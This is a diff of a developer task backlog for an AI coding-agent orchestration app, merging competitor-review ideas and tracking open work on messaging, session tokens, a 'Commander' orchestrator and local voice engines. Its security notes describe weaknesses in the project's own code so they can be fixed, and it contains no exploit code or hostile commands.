+  button class: give SessionAlias a prop instead.
+
+---
+
+### T174 — Ideas from competitor reviews `added: 2026-08-13`
+> Merged on 2026-12-01: T174 (Orca), T179 (Athas), T183 (monocode, mcp_agent_mail_rust,
+> proliferate), T184 (fx, eve, pullfrog, openchamber, clay) and T200 (October review, 48 repos).
+> One list of adoptable ideas; each keeps its old number so references (T200.1, T183.2...) resolve.
+> The messaging items (T183.5, .9, .10) moved to T165.
+
+#### T200 — October competitor review (2026-10-04)
+**Priority**: P1 for items 1-13 | **Effort**: varies | **Source**: 48 repos (spark tag `exegol`),
+two waves. Evidence, P2 and P3 items: `docs/RESEARCH/COMPETITIVE_UPDATE_2026_10.md`.
+
+Quick ones first (S):
+1. ~~Pre-trust the folder~~ and the per-repo run-command review: both shipped (2026-10-04,
+   2026-12-01, `TASK_COMPLETED/2612.md`). Left: Makefile targets and package.json scripts stay
+   outside the review; the launcher shows their command (`make dev`), as typing it would.
+11. Bundled orchestration skills on our MCP tools (paseo).
+13. Send diff comments to the agent (emdash).
+
+Then (S-M / M):
+4. ~~Follow-up queue + steer~~ shipped 2026-10-04 (`feat/queue-steer`, `TASK_COMPLETED/2610.md`).
+5. ~~Per-turn snapshot, "changes this turn", Undo turn (extends T129)~~: shipped on
+   `feat/undo-turn` (`TASK_COMPLETED/2610.md`), Claude Code hook turns only. Left: the per-file
+   history below, and turn snapshots for CLIs once they have hooks (item 9).
+   > Merged from T179.2 (`added: 2026-08-13`) on 2026-10-04: **per-file local history** as a view
+   > over the same snapshots. Athas keeps per-file snapshots with `reason: save | auto-save |
+   > restore | manual`, content hash, size, and restore-with-diff (`local-history-api.ts`). More
+   > valuable for us because AGENTS edit the files: the oplog stores git trees per operation, so
+   > there is no way to open one file and see its timeline after an agent touched it.
+6. ~~Answer agent questions~~ shipped 2026-10-04 for numbered prompts read from the screen
+   (`feat/answer-prompts`); left: notification buttons, the hook body as a cross-check. Was:
+   Answer agent questions from the Dashboard / notification (PermissionRequest hook body,
+   `ask_user` MCP tool). T133 (remote channel) depends on this.
+   > Merged from T171 (`added: 2026-08-13`) on 2026-10-04: **signed authorization over the agent
+   > bus.** When a step genuinely needs the user, the bus has no way to carry an authorization the
+   > receiver can verify (draco refused Juanito's word and stayed blocked until Antonio went to its
+   > terminal by hand). An agent escalates through the channel; the user approves once from
+   > Exegol (NotificationBus + Attention Inbox); the receiver gets an authorization **signed by
+   > Exegol**, never relayed by the requesting agent. Pairs with T169's ownership question. A
+   > human → agent send from the Dashboard thread needs a sender Exegol verifies (the removed
+   > `messages.send` accepted any sender and never delivered).
+7. React to PR checks, reviews and conflicts: merged into T142 on 2026-10-04.
+9. Hooks for Codex and other CLIs, session id from the hook: extends T191. Already there: codex
+   `hooks.json` is merged globally by `agents/wrappers.ts`; Claude's session id from the hook
+   shipped in #124.
+10. Stuck-agent watchdog ladder. First step shipped 2026-11-04 (stuck turn alert,
+    `agents/stuck-turn.ts`, `TASK_COMPLETED/2611.md`, with its follow-ups listed there); left: the
+    ladder past one alert.
+    > Merged from T184.15 (`added: 2026-08-22`) on 2026-10-04: **a CLI's own journal is a
+    > liveness signal, not just history.** clay writes a turn as `"pending"` BEFORE the request and
+    > rewrites it after, so a trailing `pending` means "running right now": scrape-free,
+    > ANSI-immune. Extends T181's store readers from "what happened" to "what is happening".
+12. Agent-driven UI over MCP (`pane_open`, `notify`).
+
+#### T184 — fx, eve, pullfrog, openchamber, clay (2026-08-22)
 **Priority**: P1 for item 5 (daily-readiness list) | **Effort**: varies | **Source**: 4-agent read
 of the repos Antonio brought + fx.sh docs. Clones under `_repos_2_learn/github.com/`. Every claim
 about OUR code below was reproduced before filing. The observability finding (14), the
@@ -839,9 +1201,7 @@ Left from the simplify of the sidecar batch (judged out of its scope):
 13. Deterministic pre-compaction: merged into T183.1.
 15. CLI journal as liveness signal: merged into T200.10.
 
----
-
-### T183 — Learnings from monocode, mcp_agent_mail_rust and proliferate `added: 2026-08-19`
+#### T183 — monocode, mcp_agent_mail_rust, proliferate (2026-08-19)
 **Priority**: P1 for items 1-3 | **Effort**: varies | **Source**: 3-agent read of the repos Antonio
 brought (2026-08-19). Clones under `_repos_2_learn/github.com/`. Every claim about OUR code below
 was re-verified before filing.
@@ -859,7 +1219,7 @@ below, context occupancy, is still open.)
    previous one and compaction is free (after compacting, the next report is simply smaller). And
    the window size is read from the CLI (`modelUsage[*].contextWindow`), never from a model table
    that goes stale. Ring in the terminal toolbar, amber 75% / red 90%.
-   → `main/tokens/log-parser.ts`, `renderer/components/terminal/TerminalToolbar.tsx`, a wave migration.
+   → `main/tokens/claude-log.ts` and `codex-log.ts`, `renderer/components/terminal/TerminalToolbar.tsx`, a wave migration.
    > Merged from T184.13, the 2026-09-28 audit token-price nit and the `COMPETITIVE_UPDATE_2026_10.md`
    > P2 "real cost from CLI events" on 2026-10-04 (one tokens and context track).
    - (T184.13) **Deterministic pre-compaction, ~30 lines and no API call**: at 90% of budget keep
@@ -894,23 +1254,9 @@ below, context occupancy, is still open.)
 
 **The coordination gaps (mcp_agent_mail_rust).** Verified against our code, not taken on faith:
 
-3. Claims TTL and 4. glob overlap: moved to T175.4 (claims track).
-5. **Commit-time guard.** Our own tool description already admits "writes through shell commands are
-   never intercepted". Their `pre-commit` hook reads active reservations from JSON in the git archive
-   — so it works with the server DOWN — and blocks by default with an explicit bypass env var. We
-   block BEFORE the write, they block after the work is done; the answer is both, not either.
-6. Threads: moved to T162 (rooms). 7. Asserted ack: moved to T175.1. 8. Idempotency payload
-   fingerprint: moved to T170.1.
-9. **`agents_list` spans every project** (`listActiveAgents` filters by status only) and cross-project
-   `agent_send` is unrestricted. Theirs has a per-agent contact policy
-   (`open|auto|contacts_only|block_all`) and a deliberately vague rejection that does not leak
-   whether the recipient exists.
-10. **A hook is a second delivery route.** We already own the channel (T123 per-agent `--settings`).
-    A `SessionStart`/`PostToolUse` hook printing unread mail costs zero PTY risk and covers exactly
-    what injection cannot: an agent parked on a permission dialog (we correctly refuse to inject),
-    providers with no boundary signal, and post-restart. INVERT both of their defaults — theirs
-    re-prints already-read mail on every Bash call, a permanent token tax.
-
+3. Claims TTL and 4. glob overlap: moved to T175.4 (claims, in T165).
+6. Threads: moved to T162 (rooms, in T165). 7. Asserted ack: moved to T175.1 (in T165). 8. Idempotency payload
+   fingerprint: moved to T170.1 (in T165).
 **The pipeline handoff (proliferate).**
 
 11. **We pass terminal scrapings between steps.** `{{previousOutput}}` resolves to `outputSummary`,
@@ -922,7 +1268,7 @@ below, context occupancy, is still open.)
     → `main/pipeline/context.ts`, `pipeline-step-handler.ts`, `packages/shared/src/types/pipeline.ts`
     > Merged from T193.12 on 2026-10-04: `{{diff}}` (up to 16 MiB) goes into argv; over ~1MB the
     > spawn fails. Pass via file.
-12. Durable delegation outbox: moved to T170.3.
+12. Durable delegation outbox: moved to T170.3 (in T165).
 13. **One documented canonical lock-acquisition order.** We acquire worktree locks, DB writes and
     sidecar RPCs in whatever order each call site needed. (The fan-out cap half was dropped
     2026-10-04: no MCP tool spawns agents.)
@@ -930,107 +1276,7 @@ below, context occupancy, is still open.)
 
 (The not-worth-copying list moved to `RESEARCH/COMPETITIVE_UPDATE_2026_08.md` on 2026-10-04.)
 
----
-
-### T182 — Findings from the round-9 code review `added: 2026-08-19`
-**Priority**: P1 for item 8 (daily use); rest P2 | **Effort**: S-M each | **Source**: 4-agent correctness review
-over `eb6b37e..HEAD` (the T175/T180/T170.1/T166.1/T179.3/T181 wave)
-
-Everything below was CONFIRMED by execution, not by reading. The fixes that shipped with the
-review are in `TASK_COMPLETED/2608.md`; these are the ones that need more than a patch.
-
-1. `ppid` is client-supplied, so the process-tree fallback can name another agent: moved to T173.
-2. (Symlinked claim paths shipped 2026-08-19; the `pathsOverlap` residual moved to T175.4.)
-3. Repo-authored run commands review: merged into T200.1.
-4. **A `queued` message whose receiver's pane was closed reports `delivered: false` on
-   retry** — `agent-messaging.ts#duplicateResult` → `getMessageEntry` returns undefined when
-   either FK is NULL, and `messages` FKs are `ON DELETE SET NULL`. Closing a pane now archives
-   rather than deletes (shipped), so this needs a real delete to trigger — but denormalizing
-   the sender/receiver ids onto the message row would close it for good.
-5. `identityMemo`: merged into T173.
-6. **The MCP activity ring loses "connected but never spoke"** — `exegol-server.ts` announces
-   a connection lazily on the first non-`check_path` message, so a shim that connects and dies
-   before its first `list_tools` produces zero records. Announce on the first AUTHENTICATED
-   message instead.
-8. **`listSessionHistory` pagination has no pager yet** — the `, a.id DESC` tiebreaker shipped,
-   but `history.list` still takes no `offset` and the UI has no paging. Add both together.
-
----
-
-### T181 — Session history per repo `added: 2026-08-18`
-**Priority**: P2 | **Effort**: S remaining | **Source**: Antonio, 2026-08-18
-
-Core shipped 2026-08-18 (see `TASK_COMPLETED/2608.md`): retention, the merged timeline, and
-local-store adapters for claude-code / codex / opencode. Remaining:
-
-- **Resume from history.** The rows carry the provider's own session id; the launch modal
-  already knows how to resume. A local session Exegol never launched is the interesting case.
-- **Retention** (one sub-section: purge UI, policy file, shell rows). Merged 2026-10-04.
-  - **Purge UI.** Nothing is deleted automatically any more, and `oplog` stores git trees, so the
-    DB grows. There is no user-facing way to reclaim it: Settings needs a size readout and an
-    explicit "purge older than N".
-  - **One retention policy**: retention has three homes and no statement of policy: the shell
-    delete and the ANSI-memory delete in `cleanupStaleData`, plus `agent_events` at 30 days in
-    `notify-handler.ts`. One `db/retention.ts` declaring per-table policy, invoked once.
-  - **`shell` rows are still deleted at startup**, so a terminal tab never appears in history.
-    Correct today (no task, no score); revisit if plain terminals become worth remembering.
-    Deeper, from the round-9 simplify: the *trigger* is wrong. Every other part of the shell
-    lifecycle is handled at EXIT (`agent-session-callbacks.ts` skips scoring/memory/final_output;
-    the renderer store auto-cleans on final status). Delete the row where the shell ends and the
-    startup sweep disappears; it also currently runs before `runStartupRecovery`, whose
-    reattach has explicit handling for shells still alive in the sidecar.
-- `cli_type === "shell"` literal in ~19 places (`isEphemeral` capability): moved to T191.
-- **Derive `capabilities.json` instead of hand-maintaining it.** The parity test stops a
-  procedure shipping dead, but it also makes the trpc half of the allowlist a copy of the
-  router — it can no longer deny anything. The property worth keeping is deny-by-default for
-  a compromised renderer (browser panes are webviews in this app), so the fix is to mark
-  intent AT the router (a `rendererProcedure` builder or `.meta({ exposed: true })`) and
-  generate the file from that, asserting only "exposed ⇔ listed". Then a new procedure is
-  denied until someone opts it in.
-- Normalize paths inside `db/queries/path-claims.ts`: moved to T175.4.
-- Per-provider filesystem knowledge (`configDir`, `localHistory`): moved to T191.
-
----
-
-### T175 — Coordination follow-ups deferred from the round-7 simplify `added: 2026-08-13`
-**Priority**: P2 | **Effort**: M | **Source**: 4-agent /simplify over `test/agent-collab-round6`
-
-Real findings that needed more than a cleanup, so they were not folded into that branch.
-(Item 1 — enforcing claims — shipped 2026-08-16; see `TASK_COMPLETED/2608.md`.)
-
-1. **`consumed` means two different things.** Pull-consumed is a receipt (the agent's own
-   authenticated call); turn-consumed is an inference ("a boundary happened after we wrote bytes")
-   that a swallowed submit would report as read. Either add provenance (`via: "pull" | "turn"`) or
-   reserve `consumed` for evidenced reads and call the inferred one `presumed_read`. Absorbs T183.7:
-   mcp_agent_mail asserts it (`ack_required` → `acknowledge_message` → `ack_ts`, plus a "sent N ago,
-   still unacked" view).
-2. **`MAX_MESSAGE_CHARS` (12 000) is now incoherent with pointer delivery.** The cap existed because
-   of the paste; bodies now travel as JSON over a socket. The cap is exactly what forces senders to
-   split at send time — the bug pointer delivery was built to kill. Raise it hard, or drop it and
-   bound total queued bytes instead.
-3. **The worktree preference is honoured by 1 of 4 launchers.** `SpawnAgentModal` reads it;
-   `QuickLaunchBar` and `EmptyPaneContent` omit `useWorktree` entirely (→ shared tree) and
-   `ParallelSpawnModal` hardcodes `true`. If it is a project property it belongs in
-   `projects.default_isolation` (that table already has `default_branch`/`default_ide`) and should
-   be read in `agent-spawn-flow`, not per call site. Matters more now: whether a spawn shares the
-   tree decides whether path claims are load-bearing or dead code.
-4. **Claims track: no human surface, no TTL, prefix-only overlap.** Zero tRPC/UI references: the
-   user arbitrates a stuck claim but cannot see or break one, and a stuck `waiting_input` agent holds
-   its files forever (`w3_004_path_claims` has no `expires_at`). Absorbs:
-   - T183.3 TTL: mandatory, clamped [60s, 1y], default 1h, plus renew, force-release, expiry sweep
-   - T183.4 globs: `pathsOverlap` (`path-claims.ts:46`) is `a===b || startsWith`, so
-     `src/**/*.test.ts` never overlaps `src/auth.test.ts`. Conflicts with the T172.1 decision
-     ("NOT globs", module header): decide before building
-   - T181/T182.2 residual: `canonical()` inside `db/queries/path-claims.ts` on insert and every
-     comparison, so no caller can store an unresolved path
-5. **`warnIfCommittable` is a log line nobody reads** for a credential in the user's repo. The
-   NotificationBus already carries `resource:warning`/`budget:warning`; this deserves the same.
-   (Made async in round 7 so it no longer blocks the spawn path.)
-6. Composer-ready / `emitsTurnBoundaries`: merged into T191.
-
----
-
-### T174 — Learnings from Orca (stablyai) `added: 2026-08-13`
+#### T174 — Orca (2026-08-13)
 **Priority**: P2 | **Effort**: varies | **Source**: 2-agent code read of stablyai/orca, 2026-08-13
 (clone at `~/_repos_2_learn/github.com/stablyai/orca`)
 
@@ -1047,7 +1293,7 @@ Still worth taking, roughly by value:
   declares a marker + anchor (codex `›`, opencode `ESC[?25h`, grok `❯` anchored to alt-screen and
   REVOKED on exit because starship uses the same glyph). We took the provider-agnostic half
   (`ESC[?2004h`); the per-provider table is the precise version.
-- One-outstanding-delivery-per-run in DDL + replay-until-ack: moved to T170.3.
+- One-outstanding-delivery-per-run in DDL + replay-until-ack: moved to T170.3 (in T165).
 - **Declare which signal is authoritative and which is fallback.** We run THREE paths for one
   job — OSC-777 through the PTY, hook events dropped as files, and the scraped output parser —
   with the precedence living implicitly in the order of `if`s. That has already cost us: the
@@ -1078,9 +1324,7 @@ Still worth taking, roughly by value:
 - Symlinked shared `node_modules` and background worktree deletion: merged into T142 (worktree
   hygiene).
 
----
-
-### T179 — Complements from Athas (athasdev/athas) `added: 2026-08-13`
+#### T179 — Athas (2026-08-13)
 **Priority**: P2 | **Effort**: S-M each | **Source**: competitor read, clone at
 `~/_repos_2_learn/github.com/athasdev/athas`
 
@@ -1105,247 +1349,97 @@ out — it needs an LSP we do not have.)
 
 ---
 
-### T170 — Messaging durability + generalized idempotency `added: 2026-08-13`
-**Priority**: P2 | **Effort**: M | **Source**: 4-agent /simplify over the T165/T168 round (2026-08-13)
+### T217: Colabs, inbox and notes (design first) `added: 2026-11-06`
 
-Follow-ups the review flagged as right-but-bigger than that commit.
-(Item 1 — delivery state in the DB — shipped 2026-08-16; see `TASK_COMPLETED/2608.md`.)
+Design, decisions and plan: `docs/RESEARCH/COLABS_INBOX_NOTES_DESIGN_2026_11.md` (section 9, Plan). Steps 0-4 and 6 (inbox, colabs, notes, Memory and Knowledge retired, Forward / Save as note / Send as issue), step 7 part 1 (`exegol://capture`, `exegol inbox add`) and colab notices shipped: `TASK_COMPLETED/2611.md`, 2026-11-06 to 2026-11-23. Left:
+- Step 5: measure on Irma and the blueprint across Claude Code, Codex and Devin (do they write, do they close, is it worth keeping)
+- Step 7 part 2: the browser extension, and research the system right click
+- Step 8 (only if asked for): phone, review pass
 
-1. **Generalize idempotency to the RPC layer.** Today only `agent_send` is safely
-   retryable, and the retry is performed by the MODEL following prose. The shim already has
-   a per-call id — make it stable across reconnects and have the server replay the recorded
-   response for a repeated id. Then every tool is retryable and the shim can retry itself.
-   Build it when the SECOND tool needs it, not with another bespoke key. Absorbs T183.8: the
-   same `client_key` with a different body silently returns the old message; store a payload
-   fingerprint and error on mismatch.
-2. Tokenless config: moved to T173.
-3. **Durable delivery outbox.** Absorbs T183.12 and the T174 DDL note: deliveries table with
-   lease token, `attempt_count`, `next_attempt_at`, dead-letter, written in the SAME transaction
-   as the terminal turn event; one outstanding delivery per run enforced in DDL, replay until ack.
+### T218: Recover sessions after an API or network error `added: 2026-11-06`
 
----
+Done through the Commander (`session_retry`, T224, in `TASK_COMPLETED/2611.md`): it continues a session whose last turn is an API or network error, 3 times an hour. Left: the same with no Commander running (a sweep of its own, after about 3 minutes), the sessions in that state listed in the UI, and the error lines of Codex and the other CLIs taken from real samples. Never retry a turn waiting on a person. Hide's `watch` is a reference for the timing.
 
-### T166 — MCP shim architecture (deferred from the 2026-08-12 shim review) `added: 2026-08-12`
-**Priority**: P2 | **Effort**: M-L | **Source**: 4-agent shim /simplify — security + correctness landed same day; these are the architectural residuals
+### T219: Sessions survive an app update `added: 2026-11-06`
 
-(Input caps and the credential warning shipped 2026-08-16; see `TASK_COMPLETED/2608.md`.
-The `.gitignore` upsert bullet was DROPPED: [[T173]] settled that Exegol must not gitignore
-files a team may legitimately version — the warning goes to the human instead. The sidecar's
-own NDJSON reader, `session.clear` and the linear `createNdjsonBuffer` shipped 2026-10-01; see
-`TASK_COMPLETED/2610.md`.)
+From the Hide comparison. Done: a compatible sidecar with live sessions stays through an update (`SIDECAR_COMPATIBLE_SINCE`). Left, on hold until Rigo and Neptali report on Windows: Windows still stops the sidecar on every update because the installer cannot replace files in use, and a forced replacement still ends PTYs. Running it from a versioned copy outside the bundle means copying Electron per version or a small native holder, plus several sidecars at once in `PtyHost`. Design, not code, from Hide: its licence is FSL-1.1.
 
-- **MCP recall is FTS-only**: `exegol-tools.ts` calls `searchMemories` without
-  `ollamaConfig`, while `ipc/procedures/memory.ts` passes it — agents get worse recall than
-  the UI for the same store.
+### T224: Commander, what is left `added: 2026-11-07`
+**Priority**: P2 | **Effort**: M | **Source**: Antonio. Phase 1 is in `TASK_COMPLETED/2611.md`;
+design in `RESEARCH/COMMANDER_DESIGN_2026_11.md`.
 
-- **`hello` handshake on connect** (shim version, agentId, token source, pid): today the
-  server logs `shim #7` and cannot tell a returning shim from a stranger, nor a stale one
-  from a current one. With it: "3 agents on an outdated shim — restart those sessions"
-  becomes a surfaced, actionable state instead of an invisible failure. Also lets the shim
-  `report` its own state (outbox depth, outage duration, token source) into the activity
-  ring — today the shim is observability-dark (stderr is swallowed by the CLI).
-- **Shim as a thin pipe**: forward raw MCP messages (`mcp_message {token, msg}`) so
-  initialize/ping/tools-list/tools-call/result-encoding all run in the RUNNING app. What
-  stays frozen in a shim then is irreducible: framing, token resolve, reconnect (~60 LOC
-  vs ~270). Every future drift stops needing a per-method proxy.
-- Descriptor table for the per-provider config writers: moved to T191.
-- **Drop `EXEGOL_ACCESS_MODE`**: display-only, stale by construction (never rewritten when
-  the user changes mode), never delivered to codex; enforcement is 100% server-side.
-- codex cwd→token 1:1: moved to T173.
-- **Socket squat probe**: `connect()` succeeding is treated as "another Exegol owns it" —
-  verify `lstat` isSocket + uid, and handshake before trusting; surface "refused to start"
-  in the MCP panel instead of one log line.
-- Extract `provisionAgentMcp`/`deprovision` out of `buildPtyInvocation` (a command builder
-  that writes files, mutates the token registry and starts a socket server).
+- Phase 2 leftover: installing a newer CLI release for a session (today it only restarts onto an
+  installed one), and the feed's window and cap tuned on real days
+- Phase 3 is built (alert_person, floating chat): hear the chime, see the notice and try the
+  floating chat live
+- Acting for the person (Antonio, 2026-11-10): a session refused a Commander instruction because the owner had not authorized it, which is right for deletes and drastic changes but blocks an approved PR merge. Idea: when the person approves something in the Commander's chat, Exegol (not the Commander) marks the message it sends as on the person's behalf, only with a recent message of theirs, never for destructive actions
+- Decide whether its project stays out of Company and the project lists
+- Combined view (Antonio, 2026-11-09): built as a third tab to compare. Decide which stays: Commander and Company apart, or Combined; then remove the loser, remember the Commander panel's width, and pick its side
+- First run for someone else (Antonio, 2026-11-09): a clean machine must reach the Commander's prompt with no terminal step. Claude's trust gate is pre-answered; check each other CLI's first-run prompts in its home (Codex's trust prompt, logins) and answer or show them. And a first look: on its first start the Commander reviews the fleet and says what needs the person, with that state shown in the tab ("Reviewing the fleet") instead of an empty chat
+- A session at its prompt counted as holding a draft with nothing typed (Antonio, 2026-11-09). Fixed on 2026-11-10: keys that add no text no longer restart the 10 minutes, so a wrong count ends 10 minutes after the last text change. Still unknown: what left the count above zero (the `[Draft] <id> started` and `queue held: draft (N char(s), ...)` lines of a live round show it). Word and line deletes the bytes cannot size (Ctrl+W, Option+Backspace, Ctrl+K, Esc Esc) are the likely cause; a fix that does not guess would read the CLI's prompt box on screen
+- A file path or link clicked in a chat on Commander or Combined leaves the Dashboard for the project's layout (Antonio, 2026-11-10): open it in place (the file window, a browser) and keep the view
+- Directing sessions (Antonio, 2026-11-10): he opens named sessions in a project and tells the Commander which one works and which review; the Commander sends each its instruction and follows the exchange. The principal is the first live session created in the project (following `resumed_from`), later ones are secondary, and another can be marked. The see step is built (`main` and `talks_with` in `fleet_status`, `session_messages`, a feed line when they write; in `TASK_COMPLETED/2611.md`). The manual mark is built too (a Main control in the session's toolbar, a Main badge on Company desks and the Commander's fleet; in `TASK_COMPLETED/2611.md`). Pending: direct (one tool for worker plus reviewers, an alert when the cycle ends or stalls). Open: whether the Commander only watches a review cycle or may push it. Elements from Roma to weigh for the order itself (returned apart from status, a message on every write, a liveness rule, duplicates by id): `RESEARCH/ROMA_ANALYSIS_2026_11.md`
+- Verify live: start on Claude Code, fleet_status, a message to a session, a thread in a project,
+  a note of its own, suspend, add a project, a feed message after a session ends its turn,
+  session_restart; then on another CLI
+- Voice items moved to T222 on 2026-12-01
 
----
+### T225: Company chat shows what each tool did `added: 2026-11-07`
+**Priority**: P2 | **Effort**: S | **Source**: Antonio, 2026-11-07 (screenshot: "Bash x5" says
+little). The chat keeps only tool names on purpose (`parseClaudeLine`, `parseCodexLine`). The
+transcripts hold more: Claude's Bash `description` (written for people, e.g. "Run all gates"), Read,
+Edit and Write `file_path`, Edit's old/new text (lines added and removed), Agent `description`,
+and each tool_result's error flag; Codex keeps function call arguments. Show per group the
+descriptions, files touched with +/- lines and a failed mark. Never commands' output, file
+contents or env values; paths relative to the project.
 
-### T172 — Orchestration primitives (from a real coordinated round) `added: 2026-08-13`
-**Priority**: P1 | **Effort**: L (split before starting) | **Source**: Juanito's round-2 report,
-2026-08-13 — one claude coordinating a codex + an opencode across 3 tasks / 9 files / 0 collisions
+### T222: Voice, Exegol speaks and listens `added: 2026-11-05`
+> Merged on 2026-12-01: T222 (Exegol speaks, `added: 2026-11-06`), T215 (voice orchestrator,
+> `added: 2026-11-05`) and the voice items of T224. Dictation accuracy stays in T214.
 
-Validated first, so we don't undo it: stable identity, `message_id`/`in_reply_to`, and the
-pre-authorization clause all held for a full assign → work → report → review → feedback cycle.
-The gaps below are what the coordinator had to cover BY HAND.
+**Priority**: P2 (orchestrator P3) | **Effort**: M per item
 
-(Items 1, 5, 6 and 7 shipped in 746d466; archived in `TASK_COMPLETED/2610.md` on 2026-10-04.)
+#### Speaking (T222)
+Agent replies read aloud on the machine, as an option beside dictation. No text leaves it and none reaches a log. Built for the Commander's chat with Kokoro (T224 phase 4, `main/speech/`); left: the other sessions' chats, a second engine, and what follows.
 
-2. **Reports are claims, not evidence.** Both agents reported "lint clean, tsc exit 0" and both
-   were telling the truth — but the coordinator could only know by re-running everything. The
-   bus carries prose only. Note Exegol ALREADY observes the diff (T130 evidence, oplog, scoring):
-   the right altitude is Exegol ATTACHING what it verified (files touched, diff hash, exit codes)
-   to a message, not a self-reported `artifacts` field the agent fills in.
-3. **`status` is too coarse.** `running`/`waiting_input` doesn't say whether an agent is on MY
-   task, finished and idle, or off doing something else. Needs task-level state: who assigned
-   what, and where it is.
-4. Broadcast / shared session context: moved to T162 (rooms).
+- Engines, chosen in Settings > Models: Phonon 31m (Gradium, English only, Apache-2.0, 64 MB) and Kokoro-82M for Spanish (Apache-2.0, sherpa-onnx has it, already in the app)
+- Phonon 40m Spanish (74.6 MB) is CC BY-NC 4.0 and gated on Hugging Face, so a token and accepted terms. Antonio wants to evaluate it first: `uvx ptts --model hf://gradium/phonon-40m-es --lang es --quant q8`. If it stays, it is the person's own download, marked `commercialUse: false`, never bundled: the licence follows what the voice is used for, even in a free app. Its benchmark voices are Spanish from Spain
+- Runtime: no sherpa-onnx support found for Phonon. `ptts` is MIT or Apache-2.0: Rust crate, C library, a prebuilt command per OS, and `phonon-tts` (Wasm, browsers only). `onnx-community/phonon-31m-en-ONNX` exists, not tried. Prototype which one fits on the three systems
+- Decide when other sessions' replies are read: per session or on demand (the Commander's chat already reads prose only and stops when dictation starts). Open: stop when the mic hears it
+- Listen in English and Spanish before choosing: Gradium's comparison with Kokoro is its own
 
-**Provider behaviour differs and the orchestrator can't know in advance** (codex demanded human
-authorization, opencode asked nothing): declared per provider in T191.
+#### The Commander's voice (from T224)
+- Phase 4 (voice) is built with Kokoro. Try live: download in Settings > Models > Voice, Speak on a reply, the Voice toggle, voices and speed, speech stopping on dictation, the floating chat. Listen to Phonon 40m-es and Supertonic 3 before adding a second engine (design doc). Before a public release, decide on the eSpeak NG data (GPL-3.0, downloaded by the person, not shipped)
+- Voice latency (live run, 2026-11-10): first audio 2.7 s on a reply read by itself, because the audio made ahead starts at the turn end, when the reading does. Synthesize sentence by sentence while the reply is written, make a waiting reply's audio while the one before it plays, and check the engine's threads (1.7 s per sentence)
+- Voice research (2026-11-10): `RESEARCH/LIVE_VOICE_ALTERNATIVES_2026_11.md` (full-duplex models, hosted realtime APIs, a local cascade) and `RESEARCH/LOCAL_TTS_MODELS_2026_11.md` (Open TTS Leaderboard, small local models). What stands out: Kokoro has no streaming API (852 ms median to first audio on the leaderboard's CPU test, seconds here); `gradium/phonon-40m-es` leads Spanish with Mexican voices and its own text normalizer but is CC BY-NC and not in sherpa-onnx; Supertonic 3 is in sherpa-onnx with Spanish but its repository is archived; `n2words` / `to-words` (MIT, `es-MX`) spell out numbers and currency from Node; a live conversation with open parts is a cascade (Silero VAD, Smart Turn, streaming ASR, streaming TTS), and GPT-Live-1 is the hosted full-duplex layer built to delegate. Nothing was listened to or run on this machine
+- Voice, replies that pile up (Antonio, 2026-11-10): the feed now waits while a reply is read. Reference to compare if that is not enough: when replies were left waiting behind a long reading, ask the Commander for one spoken summary of them instead of reading each (costs a turn and leaves unheard replies in the chat)
+- Voice, how it reads (Antonio, 2026-11-10): numbers, costs and symbols come out wrong in Spanish. Collect cases with the reading notes, then normalize them before the engine (amounts, versions, times) or try another engine
 
-**Remaining**: 2 (attach the diff Exegol already captures — highest value of what's left) and
-3 (task-level state).
+#### Live conversation and the orchestrator (T215 + T224)
+- (T215) Talk to Exegol one to one and let it route work to each project and session. An always-open mic makes sense here, not for dictation, and only with a local wake word or push to talk, a visible listening state, and nothing stored or sent before it. Builds on Company (who is doing what) and agent messages (delivery at turn boundaries). Open: what routes the request, and how a wrong target is caught before it reaches an agent.
+- Live conversation (Antonio, 2026-11-10), the goal for voice: the person works in one project, the Commander watches the rest, says what it sees and takes spoken answers. Steps: a "talk to the Commander" key from anywhere (held or toggle, his choice pending); the feed's important lines spoken in one sentence, the rest on request, with a mute; a line of what it is reviewing; then listening after it speaks and barge-in by voice. Local models make this turn-based; full duplex needs a realtime model on a GPU server or a paid service. References: Zyphra/ZONOS3-Mini (MIT TTS, 0.66 GB quantized, ggml/MLX/WebGPU, voice cloning; a second engine over local HTTP, not a sherpa-onnx model), adventists-ai/sophon-realtime (Apache-2.0 full-duplex 32B, one 80 GB GPU, OpenAI-Realtime-style socket and a gateway that delegates to a larger model) Also caramel-1 (Apache-2.0, 413M, full duplex on a laptop, trained on speech only so it has no text or tools and does not make sense yet: one to watch, in the alternatives doc)
 
----
+### T230: Assistants, schedules and outside agents (analysis first) `added: 2026-11-20`
+**Priority**: P3 | **Effort**: analysis, then one task per idea | **Source**: `RESEARCH/BOTS_AND_OUTSIDE_AGENTS_2026_11.md` (Orca Bots, TaroBird, TalkTo)
 
-### T173 — Per-session MCP identity, no token in a repo file `added: 2026-08-13`
-**Priority**: P1 (security hygiene) | **Effort**: M | **Source**: Juanito, 2026-08-13 · merges T166 codex cwd→token, T170.2, T182.1
-> Merged from T182.5 on 2026-10-04: **`identityMemo` never evicts** (`mcp/exegol-server.ts`):
-> keyed on a client-supplied pid, overwritten but never deleted, and never consulted on the path
-> it was written for (the claim guard sends no `ppid`). Wire it to a bounded cache or delete it,
-> as part of the `resolveContext` cleanup below.
-
-`opencode.json` (repo root) carries `EXEGOL_MCP_TOKEN_FILE`; `.mcp.json`, `.gemini/settings.json`,
-`.devin/`, `.agents/` are the same shape. The credential is bounded — per session, revoked on
-exit, and the server rejects tokens whose agent isn't live — but it should not be committable at
-all. Exegol must NOT gitignore these itself: they are legitimate project config a team may want
-versioned, and we only insert the `exegol` key. Shipped for now: a warning at spawn when the
-file isn't ignored.
-
-Real fix, and it deletes code rather than adding it: wherever the CLI forwards its env to MCP
-servers, the per-session token already arrives via the PTY (`EXEGOL_MCP_TOKEN_FILE` + shim
-env-preference) and the file needs no secret at all. Verify per provider with TWO sessions of the
-same provider in one cwd; the single-session case looks identical either way and proves nothing.
-For every CLI that forwards, drop the file token, the multi-binding registry, the `ps` walk and
-the `-32003` ambiguity path.
-
-Where a CLI does NOT forward (codex today): two codex agents in one cwd still share a token file
-at runtime. Force a unique cwd for on-disk-token flavors or refuse the second; persist cwd on the
-agent row (reattach, exit cleanup and pipeline agents all re-derive it today).
-
-Then close the forgery hole (was T182.1): `ppid` is client-supplied, so
-`mcp/exegol-server.ts#resolveContext` can resolve an agent as a sibling; access is capped at the
-caller's token but the IDENTITY is the sibling's, so `agent_send` can be forged and
-`release_paths` can drop a claim. Once no token is shared, require `resolveByParentPid` to land
-inside the token's own bindings and delete the fallback. Node exposes no `SO_PEERCRED`.
+Not decided. Ideas kept from the review, each to be weighed for what it really gives before any is built:
+- Events from outside that wake a session, and answering where the question was asked: who may activate, from where, when
